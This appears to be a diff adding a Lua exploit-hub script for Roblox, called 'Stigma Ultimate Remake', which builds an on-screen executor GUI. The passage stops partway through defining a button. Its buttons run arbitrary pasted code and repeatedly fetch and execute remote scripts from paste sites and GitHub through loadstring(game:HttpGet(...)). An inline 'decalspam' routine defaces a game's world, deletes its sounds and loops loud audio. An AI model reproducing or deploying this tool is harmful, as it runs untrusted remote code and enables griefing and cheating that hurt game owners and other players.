@@ -1,0 +1,1243 @@
+local CoreGui = game:GetService("CoreGui")
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Parent = CoreGui
+ScreenGui.ResetOnSpawn = false
+
+local Frame = Instance.new('Frame')
+Frame.Parent = ScreenGui
+Frame.Visible = true
+Frame.Size = UDim2.new(0,618,0,392)
+Frame.Position = UDim2.new(0,48,0,-16)
+Frame.Rotation = 0
+Frame.BackgroundColor3 = Color3.fromRGB(255,255,255)
+Frame.BackgroundTransparency = 0
+Frame.BorderSizePixel = 1
+Frame.BorderColor3 = Color3.fromRGB(161,161,161)
+local frame = Frame
+local drag = false
+local dragInput
+local dragStart
+local startPos
+
+frame.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		drag = true
+		dragStart = input.Position
+		startPos = frame.Position
+		
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				drag = false
+			end
+		end)
+	end
+end)
+
+frame.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+game:GetService("UserInputService").InputChanged:Connect(function(input)
+	if input == dragInput and drag then
+		local delta = input.Position - dragStart
+		frame.Position = UDim2.new(
+			startPos.X.Scale,
+			startPos.X.Offset + delta.X,
+			startPos.Y.Scale,
+			startPos.Y.Offset + delta.Y
+		)
+	end
+end)
+
+local TextBox = Instance.new('TextBox')
+TextBox.Parent = Frame
+TextBox.Visible = true
+TextBox.Size = UDim2.new(0,370,0,216)
+TextBox.Position = UDim2.new(0,14,0,54)
+TextBox.Rotation = 0
+TextBox.BackgroundColor3 = Color3.fromRGB(255,255,255)
+TextBox.BackgroundTransparency = 0
+TextBox.BorderSizePixel = 1
+TextBox.BorderColor3 = Color3.fromRGB(161,161,161)
+TextBox.Text = [[]]
+TextBox.TextColor3 = Color3.fromRGB(27,42,53)
+TextBox.TextTransparency = 0
+TextBox.TextSize = 8
+TextBox.TextWrapped = true
+TextBox.TextScaled = false
+TextBox.Font = Enum.Font.Legacy
+TextBox.TextXAlignment = Enum.TextXAlignment.Left
+TextBox.TextYAlignment = Enum.TextYAlignment.Top
+TextBox.ClearTextOnFocus = true
+TextBox.MultiLine = false
+
+local clear = Instance.new('TextButton')
+clear.Parent = Frame
+clear.Visible = true
+clear.Size = UDim2.new(0,88,0,72)
+clear.Position = UDim2.new(0,384,0,126)
+clear.Rotation = 0
+clear.BackgroundColor3 = Color3.fromRGB(242,242,242)
+clear.BackgroundTransparency = 0
+clear.BorderSizePixel = 1
+clear.BorderColor3 = Color3.fromRGB(161,161,161)
+clear.Text = [[CLEAR]]
+clear.TextColor3 = Color3.fromRGB(27,42,53)
+clear.TextTransparency = 0
+clear.TextSize = 8
+clear.TextWrapped = false
+clear.TextScaled = false
+clear.Font = Enum.Font.Legacy
+clear.TextXAlignment = Enum.TextXAlignment.Center
+clear.TextYAlignment = Enum.TextYAlignment.Center
+clear.MouseButton1Click:Connect(function()
+TextBox.Text = ""
+end)
+
+local exe = Instance.new('TextButton')
+exe.Parent = Frame
+exe.Visible = true
+exe.Size = UDim2.new(0,88,0,72)
+exe.Position = UDim2.new(0,384,0,54)
+exe.Rotation = 0
+exe.BackgroundColor3 = Color3.fromRGB(242,242,242)
+exe.BackgroundTransparency = 0
+exe.BorderSizePixel = 1
+exe.BorderColor3 = Color3.fromRGB(161,161,161)
+exe.Text = [[EXECUTE]]
+exe.TextColor3 = Color3.fromRGB(27,42,53)
+exe.TextTransparency = 0
+exe.TextSize = 8
+exe.TextWrapped = false
+exe.TextScaled = false
+exe.Font = Enum.Font.Legacy
+exe.TextXAlignment = Enum.TextXAlignment.Center
+exe.TextYAlignment = Enum.TextYAlignment.Center
+exe.MouseButton1Click:Connect(function()
+local code = TextBox.Text
+
+    if code and code ~= "" then
+        local success, err = pcall(function()
+            loadstring(code)()
+        end)
+
+        if not success then
+            warn("Error executing code:", err)
+        end
+    end
+end)
+
+local load = Instance.new('TextButton')
+load.Parent = Frame
+load.Visible = true
+load.Size = UDim2.new(0,88,0,72)
+load.Position = UDim2.new(0,384,0,198)
+load.Rotation = 0
+load.BackgroundColor3 = Color3.fromRGB(242,242,242)
+load.BackgroundTransparency = 0
+load.BorderSizePixel = 1
+load.BorderColor3 = Color3.fromRGB(161,161,161)
+load.Text = [[LOAD]]
+load.TextColor3 = Color3.fromRGB(27,42,53)
+load.TextTransparency = 0
+load.TextSize = 8
+load.TextWrapped = false
+load.TextScaled = false
+load.Font = Enum.Font.Legacy
+load.TextXAlignment = Enum.TextXAlignment.Center
+load.TextYAlignment = Enum.TextYAlignment.Center
+load.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/lSGqK5Ds/raw",true))()
+end)
+
+local TextLabel = Instance.new('TextLabel')
+TextLabel.Parent = Frame
+TextLabel.Visible = true
+TextLabel.Size = UDim2.new(0,152,0,24)
+TextLabel.Position = UDim2.new(0,2,0,0)
+TextLabel.Rotation = 0
+TextLabel.BackgroundColor3 = Color3.fromRGB(255,255,255)
+TextLabel.BackgroundTransparency = 1
+TextLabel.BorderSizePixel = 0
+TextLabel.BorderColor3 = Color3.fromRGB(27,42,53)
+TextLabel.Text = [[Stigma Ultimate]]
+TextLabel.TextColor3 = Color3.fromRGB(27,42,53)
+TextLabel.TextTransparency = 0
+TextLabel.TextSize = 10
+TextLabel.TextWrapped = false
+TextLabel.TextScaled = false
+TextLabel.Font = Enum.Font.Legacy
+TextLabel.TextXAlignment = Enum.TextXAlignment.Center
+TextLabel.TextYAlignment = Enum.TextYAlignment.Center
+
+local ImageLabel = Instance.new('ImageLabel')
+ImageLabel.Parent = TextLabel
+ImageLabel.Visible = true
+ImageLabel.Size = UDim2.new(0,26,0,26)
+ImageLabel.Position = UDim2.new(0,0,0,-2)
+ImageLabel.Rotation = 0
+ImageLabel.BackgroundColor3 = Color3.fromRGB(255,255,255)
+ImageLabel.BackgroundTransparency = 1
+ImageLabel.BorderSizePixel = 0
+ImageLabel.BorderColor3 = Color3.fromRGB(27,42,53)
+ImageLabel.Image = [[rbxassetid://123730178811158]]
+ImageLabel.ImageTransparency = 0
+ImageLabel.ImageRectOffset = Vector2.new(0,0)
+ImageLabel.ImageRectSize = Vector2.new(0,0)
+
+local TextLabel2 = Instance.new('TextLabel')
+TextLabel2.Parent = Frame
+TextLabel2.Visible = true
+TextLabel2.Size = UDim2.new(0,458,0,100)
+TextLabel2.Position = UDim2.new(0,14,0,280)
+TextLabel2.Rotation = 0
+TextLabel2.BackgroundColor3 = Color3.fromRGB(243,243,243)
+TextLabel2.BackgroundTransparency = 0
+TextLabel2.BorderSizePixel = 1
+TextLabel2.BorderColor3 = Color3.fromRGB(161,161,161)
+TextLabel2.Text = [[[System] Welcome Hacker Man                                                                                                         [System] Stigma Ultimate Remake By R0van_Exploiter                                                                             [System] Pls Don't Leak This Script]]
+TextLabel2.TextColor3 = Color3.fromRGB(27,42,53)
+TextLabel2.TextTransparency = 0
+TextLabel2.TextSize = 8
+TextLabel2.TextWrapped = true
+TextLabel2.TextScaled = false
+TextLabel2.Font = Enum.Font.Legacy
+TextLabel2.TextXAlignment = Enum.TextXAlignment.Left
+TextLabel2.TextYAlignment = Enum.TextYAlignment.Top
+
+local Frame_1 = Instance.new('Frame')
+Frame_1.Parent = Frame
+Frame_1.Visible = true
+Frame_1.Size = UDim2.new(0,618,0,20)
+Frame_1.Position = UDim2.new(0,0,0,26)
+Frame_1.Rotation = 0
+Frame_1.BackgroundColor3 = Color3.fromRGB(238,238,238)
+Frame_1.BackgroundTransparency = 0
+Frame_1.BorderSizePixel = 0
+Frame_1.BorderColor3 = Color3.fromRGB(27,42,53)
+
+local admin_page = Instance.new('TextButton')
+admin_page.Parent = Frame_1
+admin_page.Visible = true
+admin_page.Size = UDim2.new(0,58,0,18)
+admin_page.Position = UDim2.new(0,58,0,0)
+admin_page.Rotation = 0
+admin_page.BackgroundColor3 = Color3.fromRGB(240,240,240)
+admin_page.BackgroundTransparency = 0
+admin_page.BorderSizePixel = 1
+admin_page.BorderColor3 = Color3.fromRGB(161,161,161)
+admin_page.Text = [[Admin Panel]]
+admin_page.TextColor3 = Color3.fromRGB(27,42,53)
+admin_page.TextTransparency = 0
+admin_page.TextSize = 7
+admin_page.TextWrapped = false
+admin_page.TextScaled = false
+admin_page.Font = Enum.Font.Legacy
+admin_page.TextXAlignment = Enum.TextXAlignment.Center
+admin_page.TextYAlignment = Enum.TextYAlignment.Center
+admin_page.MouseButton1Click:Connect(function()
+    print("nothing")
+end)
+
+local exe_page = Instance.new('TextButton')
+exe_page.Parent = Frame_1
+exe_page.Visible = true
+exe_page.Size = UDim2.new(0,58,0,18)
+exe_page.Position = UDim2.new(0,0,0,0)
+exe_page.Rotation = 0
+exe_page.BackgroundColor3 = Color3.fromRGB(240,240,240)
+exe_page.BackgroundTransparency = 0
+exe_page.BorderSizePixel = 1
+exe_page.BorderColor3 = Color3.fromRGB(161,161,161)
+exe_page.Text = [[Executor]]
+exe_page.TextColor3 = Color3.fromRGB(27,42,53)
+exe_page.TextTransparency = 0
+exe_page.TextSize = 8
+exe_page.TextWrapped = false
+exe_page.TextScaled = false
+exe_page.Font = Enum.Font.Legacy
+exe_page.TextXAlignment = Enum.TextXAlignment.Center
+exe_page.TextYAlignment = Enum.TextYAlignment.Center
+exe_page.MouseButton1Click:Connect(function()
+    print("nothing")
+end)
+
+local hide = Instance.new('TextButton')
+hide.Parent = Frame_1
+hide.Visible = true
+hide.Size = UDim2.new(0,32,0,20)
+hide.Position = UDim2.new(0,556,0,0)
+hide.Rotation = 0
+hide.BackgroundColor3 = Color3.fromRGB(240,240,240)
+hide.BackgroundTransparency = 0
+hide.BorderSizePixel = 1
+hide.BorderColor3 = Color3.fromRGB(161,161,161)
+hide.Text = [[Hide]]
+hide.TextColor3 = Color3.fromRGB(27,42,53)
+hide.TextTransparency = 0
+hide.TextSize = 8
+hide.TextWrapped = false
+hide.TextScaled = false
+hide.Font = Enum.Font.Legacy
+hide.TextXAlignment = Enum.TextXAlignment.Center
+hide.TextYAlignment = Enum.TextYAlignment.Center
+hide.MouseButton1Click:Connect(function()
+    print("Nothing")
+end)
+
+local dex = Instance.new('TextButton')
+dex.Parent = Frame_1
+dex.Visible = true
+dex.Size = UDim2.new(0,30,0,20)
+dex.Position = UDim2.new(0,588,0,0)
+dex.Rotation = 0
+dex.BackgroundColor3 = Color3.fromRGB(240,240,240)
+dex.BackgroundTransparency = 0
+dex.BorderSizePixel = 1
+dex.BorderColor3 = Color3.fromRGB(161,161,161)
+dex.Text = [[Dex]]
+dex.TextColor3 = Color3.fromRGB(27,42,53)
+dex.TextTransparency = 0
+dex.TextSize = 8
+dex.TextWrapped = false
+dex.TextScaled = false
+dex.Font = Enum.Font.Legacy
+dex.TextXAlignment = Enum.TextXAlignment.Center
+dex.TextYAlignment = Enum.TextYAlignment.Center
+dex.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Dex-Explore-127619"))()
+end)
+
+local r6 = Instance.new('TextButton')
+r6.Parent = Frame_1
+r6.Visible = true
+r6.Size = UDim2.new(0,32,0,20)
+r6.Position = UDim2.new(0,524,0,0)
+r6.Rotation = 0
+r6.BackgroundColor3 = Color3.fromRGB(240,240,240)
+r6.BackgroundTransparency = 0
+r6.BorderSizePixel = 1
+r6.BorderColor3 = Color3.fromRGB(161,161,161)
+r6.Text = [[R6]]
+r6.TextColor3 = Color3.fromRGB(27,42,53)
+r6.TextTransparency = 0
+r6.TextSize = 8
+r6.TextWrapped = false
+r6.TextScaled = false
+r6.Font = Enum.Font.Legacy
+r6.TextXAlignment = Enum.TextXAlignment.Center
+r6.TextYAlignment = Enum.TextYAlignment.Center
+r6.MouseButton1Click:Connect(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/sunday102711-bit/E00KIDD-r6-by-me/refs/heads/main/R6%20Real"))()
+end)
+
+local ScrollingFrame = Instance.new('ScrollingFrame')
+ScrollingFrame.Parent = Frame
+ScrollingFrame.Visible = true
+ScrollingFrame.Size = UDim2.new(0,112,0,216)
+ScrollingFrame.Position = UDim2.new(0,488,0,54)
+ScrollingFrame.Rotation = 0
+ScrollingFrame.BackgroundColor3 = Color3.fromRGB(255,255,255)
+ScrollingFrame.BackgroundTransparency = 0
+ScrollingFrame.BorderSizePixel = 1
+ScrollingFrame.BorderColor3 = Color3.fromRGB(161,161,161)
+
+local caducus_ = Instance.new('TextButton')
+caducus_.Parent = ScrollingFrame
+caducus_.Visible = true
+caducus_.Size = UDim2.new(0,112,0,10)
+caducus_.Position = UDim2.new(0,0,0,106)
+caducus_.Rotation = 0
+caducus_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+caducus_.BackgroundTransparency = 1
+caducus_.BorderSizePixel = 0
+caducus_.BorderColor3 = Color3.fromRGB(27,42,53)
+caducus_.Text = [[caducus.txt]]
+caducus_.TextColor3 = Color3.fromRGB(27,42,53)
+caducus_.TextTransparency = 0
+caducus_.TextSize = 6
+caducus_.TextWrapped = false
+caducus_.TextScaled = false
+caducus_.Font = Enum.Font.Legacy
+caducus_.TextXAlignment = Enum.TextXAlignment.Center
+caducus_.TextYAlignment = Enum.TextYAlignment.Center
+caducus_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastebin.com/raw/XJeBNe0s"))()
+end)
+
+local roxploit = Instance.new('TextButton')
+roxploit.Parent = ScrollingFrame
+roxploit.Visible = true
+roxploit.Size = UDim2.new(0,112,0,10)
+roxploit.Position = UDim2.new(0,0,0,196)
+roxploit.Rotation = 0
+roxploit.BackgroundColor3 = Color3.fromRGB(255,255,255)
+roxploit.BackgroundTransparency = 1
+roxploit.BorderSizePixel = 0
+roxploit.BorderColor3 = Color3.fromRGB(27,42,53)
+roxploit.Text = [[ro-xploit.txt]]
+roxploit.TextColor3 = Color3.fromRGB(27,42,53)
+roxploit.TextTransparency = 0
+roxploit.TextSize = 6
+roxploit.TextWrapped = false
+roxploit.TextScaled = false
+roxploit.Font = Enum.Font.Legacy
+roxploit.TextXAlignment = Enum.TextXAlignment.Center
+roxploit.TextYAlignment = Enum.TextYAlignment.Center
+roxploit.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://scriptblox.com/raw/Universal-Script-RoXploit-by-KrystalTeam-9328"))()
+end)
+
+local c00lkidd_ = Instance.new('TextButton')
+c00lkidd_.Parent = ScrollingFrame
+c00lkidd_.Visible = true
+c00lkidd_.Size = UDim2.new(0,112,0,10)
+c00lkidd_.Position = UDim2.new(0,0,0,156)
+c00lkidd_.Rotation = 0
+c00lkidd_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+c00lkidd_.BackgroundTransparency = 1
+c00lkidd_.BorderSizePixel = 0
+c00lkidd_.BorderColor3 = Color3.fromRGB(27,42,53)
+c00lkidd_.Text = [[c00lkidd decalspam.txt]]
+c00lkidd_.TextColor3 = Color3.fromRGB(27,42,53)
+c00lkidd_.TextTransparency = 0
+c00lkidd_.TextSize = 6
+c00lkidd_.TextWrapped = false
+c00lkidd_.TextScaled = false
+c00lkidd_.Font = Enum.Font.Legacy
+c00lkidd_.TextXAlignment = Enum.TextXAlignment.Center
+c00lkidd_.TextYAlignment = Enum.TextYAlignment.Center
+c00lkidd_.MouseButton1Click:Connect(function()
+s = Instance.new("Sky")
+s.Name = "Sky"
+s.Parent = game.Lighting
+s.SkyboxBk = "http://www.roblox.com/asset/?id=8408806737"
+s.SkyboxDn = "http://www.roblox.com/asset/?id=8408806737"
+s.SkyboxFt = "http://www.roblox.com/asset/?id=8408806737"
+s.SkyboxLf = "http://www.roblox.com/asset/?id=8408806737"
+s.SkyboxRt = "http://www.roblox.com/asset/?id=8408806737" 
+s.SkyboxUp = "http://www.roblox.com/asset/?id=8408806737"
+game.Lighting.TimeOfDay = 12
+function exPro(root)
+		for _, v in pairs(root:GetChildren()) do
+			if v:IsA("Decal") and v.Texture ~= "http://www.roblox.com/asset/?id=8408806737" then
+				v.Parent = nil
+			elseif v:IsA("BasePart") then
+				v.Material = "Plastic"
+				v.Transparency = 0
+				local One = Instance.new("Decal", v)
+				local Two = Instance.new("Decal", v)
+				local Three = Instance.new("Decal", v)
+				local Four = Instance.new("Decal", v)
+				local Five = Instance.new("Decal", v)
+				local Six = Instance.new("Decal", v)
+				One.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				Two.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				Three.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				Four.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				Five.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				Six.Texture = "http://www.roblox.com/asset/?id=8408806737" -- CHANGE ID
+				One.Face = "Front"
+				Two.Face = "Back"
+				Three.Face = "Right"
+				Four.Face = "Left"
+				Five.Face = "Top"
+				Six.Face = "Bottom"
+			end
+			exPro(v)
+		end
+	end
+	function asdf(root)
+		for _, v in pairs(root:GetChildren()) do
+			asdf(v)
+		end
+	end
+	exPro(game.Workspace)
+	asdf(game.Workspace)
+for i,v in pairs(game.Workspace:GetChildren()) do
+	if v.className == "Sound" then
+		v:Stop()
+		v:Remove()	
+	end	
+end
+s = Instance.new("Sound",Workspace)
+s.SoundId = "rbxassetid://72089843969979"
+s.Volume = 10
+s.Looped = true
+s.Pitch = 0.2
+s:Play()
+wait(.1)
+s:Play()
+end)
+
+local dominant = Instance.new('TextButton')
+dominant.Parent = ScrollingFrame
+dominant.Visible = true
+dominant.Size = UDim2.new(0,112,0,10)
+dominant.Position = UDim2.new(0,0,0,176)
+dominant.Rotation = 0
+dominant.BackgroundColor3 = Color3.fromRGB(255,255,255)
+dominant.BackgroundTransparency = 1
+dominant.BorderSizePixel = 0
+dominant.BorderColor3 = Color3.fromRGB(27,42,53)
+dominant.Text = [[dominant executor.txt]]
+dominant.TextColor3 = Color3.fromRGB(27,42,53)
+dominant.TextTransparency = 0
+dominant.TextSize = 6
+dominant.TextWrapped = false
+dominant.TextScaled = false
+dominant.Font = Enum.Font.Legacy
+dominant.TextXAlignment = Enum.TextXAlignment.Center
+dominant.TextYAlignment = Enum.TextYAlignment.Center
+dominant.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/GXGYokrm/raw"))() 
+end)
+
+local laser = Instance.new('TextButton')
+laser.Parent = ScrollingFrame
+laser.Visible = true
+laser.Size = UDim2.new(0,112,0,10)
+laser.Position = UDim2.new(0,0,0,56)
+laser.Rotation = 0
+laser.BackgroundColor3 = Color3.fromRGB(255,255,255)
+laser.BackgroundTransparency = 1
+laser.BorderSizePixel = 0
+laser.BorderColor3 = Color3.fromRGB(27,42,53)
+laser.Text = [[laser cat.txt]]
+laser.TextColor3 = Color3.fromRGB(27,42,53)
+laser.TextTransparency = 0
+laser.TextSize = 6
+laser.TextWrapped = false
+laser.TextScaled = false
+laser.Font = Enum.Font.Legacy
+laser.TextXAlignment = Enum.TextXAlignment.Center
+laser.TextYAlignment = Enum.TextYAlignment.Center
+laser.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/8XIWfV1h"))() 
+end)
+
+local xester = Instance.new('TextButton')
+xester.Parent = ScrollingFrame
+xester.Visible = true
+xester.Size = UDim2.new(0,112,0,10)
+xester.Position = UDim2.new(0,0,0,126)
+xester.Rotation = 0
+xester.BackgroundColor3 = Color3.fromRGB(255,255,255)
+xester.BackgroundTransparency = 1
+xester.BorderSizePixel = 0
+xester.BorderColor3 = Color3.fromRGB(27,42,53)
+xester.Text = [[xester.txt]]
+xester.TextColor3 = Color3.fromRGB(27,42,53)
+xester.TextTransparency = 0
+xester.TextSize = 6
+xester.TextWrapped = false
+xester.TextScaled = false
+xester.Font = Enum.Font.Legacy
+xester.TextXAlignment = Enum.TextXAlignment.Center
+xester.TextYAlignment = Enum.TextYAlignment.Center
+xester.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet(('https://pastebin.com/raw/1p9gSWK4'),true))()
+end)
+
+local grab_knife_ = Instance.new('TextButton')
+grab_knife_.Parent = ScrollingFrame
+grab_knife_.Visible = true
+grab_knife_.Size = UDim2.new(0,112,0,10)
+grab_knife_.Position = UDim2.new(0,0,0,136)
+grab_knife_.Rotation = 0
+grab_knife_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+grab_knife_.BackgroundTransparency = 1
+grab_knife_.BorderSizePixel = 0
+grab_knife_.BorderColor3 = Color3.fromRGB(27,42,53)
+grab_knife_.Text = [[grab knife.txt]]
+grab_knife_.TextColor3 = Color3.fromRGB(27,42,53)
+grab_knife_.TextTransparency = 0
+grab_knife_.TextSize = 6
+grab_knife_.TextWrapped = false
+grab_knife_.TextScaled = false
+grab_knife_.Font = Enum.Font.Legacy
+grab_knife_.TextXAlignment = Enum.TextXAlignment.Center
+grab_knife_.TextYAlignment = Enum.TextYAlignment.Center
+grab_knife_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Icalock/Server/refs/heads/main/Grab%20V4.txt", true))()
+end)
+
+local sledgehammer_ = Instance.new('TextButton')
+sledgehammer_.Parent = ScrollingFrame
+sledgehammer_.Visible = true
+sledgehammer_.Size = UDim2.new(0,112,0,10)
+sledgehammer_.Position = UDim2.new(0,0,0,66)
+sledgehammer_.Rotation = 0
+sledgehammer_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+sledgehammer_.BackgroundTransparency = 1
+sledgehammer_.BorderSizePixel = 0
+sledgehammer_.BorderColor3 = Color3.fromRGB(27,42,53)
+sledgehammer_.Text = [[sledgehammer.txt]]
+sledgehammer_.TextColor3 = Color3.fromRGB(27,42,53)
+sledgehammer_.TextTransparency = 0
+sledgehammer_.TextSize = 6
+sledgehammer_.TextWrapped = false
+sledgehammer_.TextScaled = false
+sledgehammer_.Font = Enum.Font.Legacy
+sledgehammer_.TextXAlignment = Enum.TextXAlignment.Center
+sledgehammer_.TextYAlignment = Enum.TextYAlignment.Center
+sledgehammer_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Sledge-hammer-lua-by-me-lmao-70926"))()
+end)
+
+local mystic_ = Instance.new('TextButton')
+mystic_.Parent = ScrollingFrame
+mystic_.Visible = true
+mystic_.Size = UDim2.new(0,112,0,10)
+mystic_.Position = UDim2.new(0,0,0,86)
+mystic_.Rotation = 0
+mystic_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+mystic_.BackgroundTransparency = 1
+mystic_.BorderSizePixel = 0
+mystic_.BorderColor3 = Color3.fromRGB(27,42,53)
+mystic_.Text = [[mystic.txt]]
+mystic_.TextColor3 = Color3.fromRGB(27,42,53)
+mystic_.TextTransparency = 0
+mystic_.TextSize = 6
+mystic_.TextWrapped = false
+mystic_.TextScaled = false
+mystic_.Font = Enum.Font.Legacy
+mystic_.TextXAlignment = Enum.TextXAlignment.Center
+mystic_.TextYAlignment = Enum.TextYAlignment.Center
+mystic_.MouseButton1Click:Connect(function()
+ loadstring(game:HttpGet("https://pastebin.com/raw/AaDfrnFK"))()
+end)
+
+local all_seeing_hand_ = Instance.new('TextButton')
+all_seeing_hand_.Parent = ScrollingFrame
+all_seeing_hand_.Visible = true
+all_seeing_hand_.Size = UDim2.new(0,112,0,10)
+all_seeing_hand_.Position = UDim2.new(0,0,0,116)
+all_seeing_hand_.Rotation = 0
+all_seeing_hand_.BackgroundColor3 = Color3.fromRGB(255,255,255)
+all_seeing_hand_.BackgroundTransparency = 1
+all_seeing_hand_.BorderSizePixel = 0
+all_seeing_hand_.BorderColor3 = Color3.fromRGB(27,42,53)
+all_seeing_hand_.Text = [[all seeing hand.txt]]
+all_seeing_hand_.TextColor3 = Color3.fromRGB(27,42,53)
+all_seeing_hand_.TextTransparency = 0
+all_seeing_hand_.TextSize = 6
+all_seeing_hand_.TextWrapped = false
+all_seeing_hand_.TextScaled = false
+all_seeing_hand_.Font = Enum.Font.Legacy
+all_seeing_hand_.TextXAlignment = Enum.TextXAlignment.Center
+all_seeing_hand_.TextYAlignment = Enum.TextYAlignment.Center
+all_seeing_hand_.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ian49972/SCRIPTS/refs/heads/main/hand",true))()
+end)
+
+local k00pgui = Instance.new('TextButton')
+k00pgui.Parent = ScrollingFrame
+k00pgui.Visible = true
+k00pgui.Size = UDim2.new(0,112,0,10)
+k00pgui.Position = UDim2.new(0,0,0,206)
+k00pgui.Rotation = 0
+k00pgui.BackgroundColor3 = Color3.fromRGB(255,255,255)
+k00pgui.BackgroundTransparency = 1
+k00pgui.BorderSizePixel = 0
+k00pgui.BorderColor3 = Color3.fromRGB(27,42,53)
+k00pgui.Text = [[k00pgui.txt]]
+k00pgui.TextColor3 = Color3.fromRGB(27,42,53)
+k00pgui.TextTransparency = 0
+k00pgui.TextSize = 6
+k00pgui.TextWrapped = false
+k00pgui.TextScaled = false
+k00pgui.Font = Enum.Font.Legacy
+k00pgui.TextXAlignment = Enum.TextXAlignment.Center
+k00pgui.TextYAlignment = Enum.TextYAlignment.Center
+k00pgui.MouseButton1Click:Connect(function()
+loadstring(game:HttpGet("https://pastefy.app/pSQcz4H9/raw"))()
+end)
+
+local anime = Instance.new('TextButton')
+anime.Parent = ScrollingFrame
+anime.Visible = true
+anime.Size = UDim2.new(0,112,0,10)
+anime.Position = UDim2.new(0,0,0,14)
+anime.Rotation = 0
+anime.BackgroundColor3 = Color3.fromRGB(255,255,255)
+anime.BackgroundTransparency = 1
+anime.BorderSizePixel = 0
+anime.BorderColor3 = Color3.fromRGB(27,42,53)
+anime.Text = [[anime skybox.txt]]
+anime.TextColor3 = Color3.fromRGB(27,42,53)
+anime.TextTransparency = 0
+anime.TextSize = 6
+anime.TextWrapped = false
+anime.TextScaled = false
+anime.Font = Enum.Font.Legacy
+anime.TextXAlignment = Enum.TextXAlignment.Center
+anime.TextYAlignment = Enum.TextYAlignment.Center
+anime.MouseButton1Click:Connect(function()
+local s = Instance.new("Sky")
+s.Parent = game.Lighting
+s.Name = "awesome skybox"
+
+while true do
+    s.SkyboxBk = "rbxassetid://21076888"
+    s.SkyboxDn = "rbxassetid://21076888"
+    s.SkyboxFt = "rbxassetid://21076888"
+    s.SkyboxLf = "rbxassetid://21076888"
+    s.SkyboxRt = "rbxassetid://21076888"
+    s.SkyboxUp = "rbxassetid://21076888"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21076945"
+    s.SkyboxDn = "rbxassetid://21076945"
+    s.SkyboxFt = "rbxassetid://21076945"
+    s.SkyboxLf = "rbxassetid://21076945"
+    s.SkyboxRt = "rbxassetid://21076945"
+    s.SkyboxUp = "rbxassetid://21076945"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077007"
+    s.SkyboxDn = "rbxassetid://21077007"
+    s.SkyboxFt = "rbxassetid://21077007"
+    s.SkyboxLf = "rbxassetid://21077007"
+    s.SkyboxRt = "rbxassetid://21077007"
+    s.SkyboxUp = "rbxassetid://21077007"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077125"
+    s.SkyboxDn = "rbxassetid://21077125"
+    s.SkyboxFt = "rbxassetid://21077125"
+    s.SkyboxLf = "rbxassetid://21077125"
+    s.SkyboxRt = "rbxassetid://21077125"
+    s.SkyboxUp = "rbxassetid://21077125"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077227"
+    s.SkyboxDn = "rbxassetid://21077227"
+    s.SkyboxFt = "rbxassetid://21077227"
+    s.SkyboxLf = "rbxassetid://21077227"
+    s.SkyboxRt = "rbxassetid://21077227"
+    s.SkyboxUp = "rbxassetid://21077227"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077345"
+    s.SkyboxDn = "rbxassetid://21077345"
+    s.SkyboxFt = "rbxassetid://21077345"
+    s.SkyboxLf = "rbxassetid://21077345"
+    s.SkyboxRt = "rbxassetid://21077345"
+    s.SkyboxUp = "rbxassetid://21077345"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077227"
+    s.SkyboxDn = "rbxassetid://21077227"
+    s.SkyboxFt = "rbxassetid://21077227"
+    s.SkyboxLf = "rbxassetid://21077227"
+    s.SkyboxRt = "rbxassetid://21077227"
+    s.SkyboxUp = "rbxassetid://21077227"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077125"
+    s.SkyboxDn = "rbxassetid://21077125"
+    s.SkyboxFt = "rbxassetid://21077125"
+    s.SkyboxLf = "rbxassetid://21077125"
+    s.SkyboxRt = "rbxassetid://21077125"
+    s.SkyboxUp = "rbxassetid://21077125"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21077007"
+    s.SkyboxDn = "rbxassetid://21077007"
+    s.SkyboxFt = "rbxassetid://21077007"
+    s.SkyboxLf = "rbxassetid://21077007"
+    s.SkyboxRt = "rbxassetid://21077007"
+    s.SkyboxUp = "rbxassetid://21077007"
+    wait(0.1)
+
+    s.SkyboxBk = "rbxassetid://21076945"
+    s.SkyboxDn = "rbxassetid://21076945"
+    s.SkyboxFt = "rbxassetid://21076945"
+    s.SkyboxLf = "rbxassetid://21076945"
+    s.SkyboxRt = "rbxassetid://21076945"
+    s.SkyboxUp = "rbxassetid://21076945"
+end
+end)
+
+local mlg = Instance.new('TextButton')
+mlg.Parent = ScrollingFrame
+mlg.Visible = true
+mlg.Size = UDim2.new(0,112,0,10)
